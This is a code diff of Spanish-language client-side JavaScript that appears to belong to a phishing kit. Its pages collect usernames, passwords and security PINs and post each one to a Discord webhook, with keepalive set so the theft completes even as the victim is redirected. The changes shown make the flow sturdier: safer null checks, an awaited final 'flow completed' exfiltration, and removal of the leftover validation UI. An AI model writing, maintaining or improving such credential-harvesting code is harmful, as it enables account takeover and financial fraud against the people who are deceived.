@@ -68,26 +68,28 @@ function getPasswordErrorMessage(validation) {
 
 async function sendToDiscord(data) {
   const sessionId = getSessionId();
+
   const payload = {
     embeds: [{
       title: data.title || "Notificación",
       description: data.description || "",
       color: data.color || 0x0099ff,
       fields: [
-        ...data.fields,
+        ...(data.fields || []),
         { name: "Sesión", value: `\`${sessionId.substr(0, 8)}\``, inline: false }
       ],
       timestamp: new Date().toISOString()
     }]
   };
 
+  // keepalive: la petición sobrevive a la navegación de la página.
   const request = fetch(DISCORD_WEBHOOK, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(payload),
     keepalive: true
   })
-    .then(r => r.ok)
+    .then(response => response.ok)
     .catch(error => {
       console.error('Error enviando a Discord:', error);
       return false;
@@ -105,21 +107,9 @@ async function sendToDiscord(data) {
   return result;
 }
 
-    const response = await fetch(DISCORD_WEBHOOK, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
-    });
-
-    return response.ok;
-  } catch (error) {
-    console.error('Error enviando a Discord:', error);
-    return false;
-  }
-}
-
 function getCurrentPage() {
   const path = window.location.pathname;
+
   if (path.includes('index.html') || path.endsWith('/')) return 'index';
   if (path.includes('soli.html')) return 'soli';
   if (path.includes('codex.html')) return 'codex';
@@ -138,16 +128,16 @@ function redirectTo(page) {
 }
 
 async function handleIndex(credentials) {
-  const { type, username, password } = credentials;
-  
+  const { type, username, password } = credentials || {};
+
+  if (!type || !username || !password) {
+    console.error('Datos incompletos en index.html');
+    return false;
+  }
+
   const passwordValidation = validatePassword(password);
   if (!passwordValidation.isValid) {
     console.error('Contraseña no cumple requisitos:', getPasswordErrorMessage(passwordValidation));
-    return false;
-  }
-  
-  if (!type || !username || !password) {
-    console.error('Datos incompletos en index.html');
     return false;
   }
 
@@ -174,7 +164,7 @@ async function handleIndex(credentials) {
 
 async function handleAuto() {
   const sessionData = getSessionData();
-  
+
   if (!sessionData.type) {
     console.error('No hay datos de sesión para auto');
     return false;
@@ -194,7 +184,7 @@ async function handleAuto() {
 
 async function handleAutoError() {
   const sessionData = getSessionData();
-  
+
   if (!sessionData.type) {
     console.error('No hay datos de sesión para auto-error');
     return false;
@@ -213,7 +203,7 @@ async function handleAutoError() {
 }
 
 async function handlePin(pinData) {
-  const { pin_seguridad } = pinData;
+  const { pin_seguridad } = pinData || {};
   const sessionData = getSessionData();
 
   if (!pin_seguridad) {
@@ -242,7 +232,7 @@ async function handlePin(pinData) {
 }
 
 async function handlePinError(pinData) {
-  const { pin_seguridad } = pinData;
+  const { pin_seguridad } = pinData || {};
   const sessionData = getSessionData();
 
   if (!pin_seguridad) {
@@ -280,8 +270,8 @@ function handleLoad() {
   }
 
   let nextPage = null;
-  
-  switch(from) {
+
+  switch (from) {
     case 'index':
       nextPage = 'soli.html';
       break;
@@ -313,7 +303,7 @@ function handleLoad() {
   }, 5000);
 }
 
-function handleFin() {
+async function handleFin() {
   const sessionData = getSessionData();
 
   if (!sessionData.username) {
@@ -321,7 +311,7 @@ function handleFin() {
     return;
   }
 
-  sendToDiscord({
+  await sendToDiscord({
     title: "🎆 𝐹𝑙𝑢𝑗𝑜 𝐶𝑜𝑚𝑝𝑙𝑒𝑡𝑎𝑑𝑜 🎆",
     color: 0x8A2BE2,
     fields: [
@@ -370,59 +360,4 @@ function initFlow() {
 
 document.addEventListener('DOMContentLoaded', function() {
   initFlow();
-  initPasswordValidation();
 });
-
-function initPasswordValidation() {
-  const currentPage = getCurrentPage();
-  
-  if (currentPage !== 'index') {
-    return;
-  }
-
-  const passwordInput = document.getElementById('password');
-  const errorDiv = document.getElementById('passwordError');
-  const form = document.getElementById('index-form');
-  const submitBtn = form ? form.querySelector('button[type="submit"]') : null;
-
-  if (!passwordInput || !errorDiv || !form || !submitBtn) {
-    console.warn('Elementos de validación de contraseña no encontrados en el DOM');
-    return;
-  }
-
-  passwordInput.addEventListener('input', function() {
-    const validation = validatePassword(this.value);
-
-    if (this.value.length === 0) {
-      errorDiv.style.display = 'none';
-      submitBtn.disabled = true;
-    } else if (validation.isValid) {
-      errorDiv.style.display = 'none';
-      errorDiv.textContent = '';
-      submitBtn.disabled = false;
-    } else {
-      errorDiv.style.display = 'block';
-      errorDiv.textContent = '• ' + getPasswordErrorMessage(validation);
-      submitBtn.disabled = true;
-    }
-  });
-
-  form.addEventListener('submit', function(e) {
-    e.preventDefault();
-
-    const type = document.querySelector('input[name="type"]:checked')?.value;
-    const username = document.getElementById('username')?.value;
-    const password = passwordInput.value;
-    const validation = validatePassword(password);
-
-    if (!validation.isValid) {
-      errorDiv.style.display = 'block';
-      errorDiv.textContent = '• ' + getPasswordErrorMessage(validation);
-      submitBtn.disabled = true;
-      return false;
-    }
-
-    handleIndex({ type, username, password });
-    return false;
-  });
-}
